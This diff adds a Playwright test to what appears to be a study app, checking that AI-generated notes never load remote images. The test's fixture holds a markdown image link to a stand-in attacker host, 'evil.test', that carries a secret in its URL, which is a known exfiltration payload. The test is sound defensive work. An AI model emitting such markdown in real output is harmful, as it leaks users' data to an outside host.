@@ -173,3 +173,18 @@ test.describe('on a phone', () => {
     }
   });
 });
+
+test("AI output never loads remote images", async ({ page }) => {
+  const leaked: string[] = [];
+  page.on("request", (r) => { if (r.url().includes("evil.test")) leaked.push(r.url()); });
+  await page.route("**/sessions/img1", (r) => r.fulfill({
+    json: {
+      status: "complete", session_id: "img1", source_title: "T", tutoring_type: "advanced", session_type: "paste",
+      notes: "Before ![x](https://evil.test/?d=secret) after", flashcards: [], quiz: [], chat_intro: "Hi", was_truncated: false,
+    },
+  }));
+  await page.goto("/study/img1");
+  await expect(page.getByText(/Before/)).toBeVisible();
+  await expect(page.locator("article img")).toHaveCount(0);
+  expect(leaked).toEqual([]);
+});
